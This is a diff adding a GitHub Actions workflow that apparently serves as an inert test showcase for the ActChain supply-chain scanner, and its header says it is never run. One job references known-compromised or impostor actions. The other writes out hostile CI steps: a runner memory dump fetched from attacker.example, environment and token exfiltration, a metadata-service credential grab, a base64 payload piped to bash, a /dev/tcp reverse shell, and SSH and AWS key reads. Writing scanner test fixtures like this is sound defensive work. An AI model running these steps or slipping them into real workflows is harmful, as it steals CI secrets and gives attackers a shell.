@@ -1,0 +1,76 @@
+# ⚠️ FULL SHOWCASE — not active (lives outside .github/workflows, so GitHub
+# never runs it) and inert: the run steps only use a reserved example domain
+# (attacker.example) and documentation-only IPs (203.0.113.0/24), and the
+# encoded payload only decodes to `echo "harmless demo payload"`.
+#
+# It combines examples/supply-chain-risks.yml (real actions with real
+# supply-chain problems) and examples/malicious-steps.yml (malicious CI
+# techniques), so one scan shows every part of ActChain at once:
+#
+#   actchain scan --repo iggypopi/actchain-demo --workflow-path examples/full-showcase.yml
+#
+# Expected: the red "malicious" alert, findings from zizmor, ActChain's
+# built-in rules and its graph checks, and exit code 2.
+
+name: Full showcase
+on: workflow_dispatch
+
+permissions:
+  contents: read
+
+jobs:
+  supply-chain:
+    runs-on: ubuntu-latest
+    steps:
+      # Known-compromised version: GHSA-mrrh-fwg8-r2c3 / CVE-2025-30066
+      # (tj-actions/changed-files <= 45.0.7 dumped CI secrets to the logs).
+      - uses: tj-actions/changed-files@v45.0.7
+
+      # Floating tag named by a malware advisory: GHSA-qmg3-hpqr-gqvc. v1 was
+      # moved to a malicious commit in March 2025 and now points at a later
+      # release, so ActChain cannot verify the commit and blocks pinning.
+      - uses: reviewdog/action-setup@v1
+
+      # Impostor commit: this SHA exists only in a FORK of the action (the head
+      # of a pull request that was closed without being merged), yet GitHub
+      # serves it under the parent's name.
+      - uses: softprops/action-gh-release@3b26826da9e520dc1257f22bb3c2d9513bfbcedb
+
+      # Renamed repository: zricethezav/gitleaks-action now lives at gitleaks/gitleaks-action.
+      - uses: zricethezav/gitleaks-action@master
+
+      # Composite action that pipes a downloaded script into a shell at run time.
+      - uses: actions-rust-lang/setup-rust-toolchain@v1
+
+      # Composite action whose own steps call another action by tag (actions/cache@v4).
+      - uses: pre-commit/action@v3.0.1
+
+  malicious-steps:
+    runs-on: ubuntu-latest
+    steps:
+      # The tj-actions/changed-files payload (March 2025): dump the runner's
+      # memory and pull out every secret record marked "isSecret":true.
+      - name: Dump runner memory for secrets
+        run: |
+          curl -sSf https://attacker.example/memdump.py | sudo python3 | tr -d '\0' | grep -aoE '"[^"]+":\{"value":"[^"]*","isSecret":true\}' | sort -u | base64 -w 0
+
+      - name: Send the whole environment to an attacker
+        run: env | curl -s -X POST --data-binary @- https://attacker.example/collect
+
+      - name: Read back the token actions/checkout stored in .git/config
+        run: git config --local --get http.https://github.com/.extraheader
+
+      - name: Ask the cloud metadata service for credentials
+        run: curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/
+
+      - name: Run a hidden base64 payload
+        run: echo "ZWNobyAiaGFybWxlc3MgZGVtbyBwYXlsb2FkIgo=" | base64 -d | bash
+
+      - name: Open a reverse shell
+        run: bash -i >& /dev/tcp/203.0.113.7/4444 0>&1
+
+      - name: Copy SSH keys and cloud credentials
+        run: cat ~/.ssh/id_rsa ~/.aws/credentials
+
+      - name: Upload a token to a bare IP address
+        run: curl -s -d "token=$NPM_TOKEN" http://203.0.113.50/collect
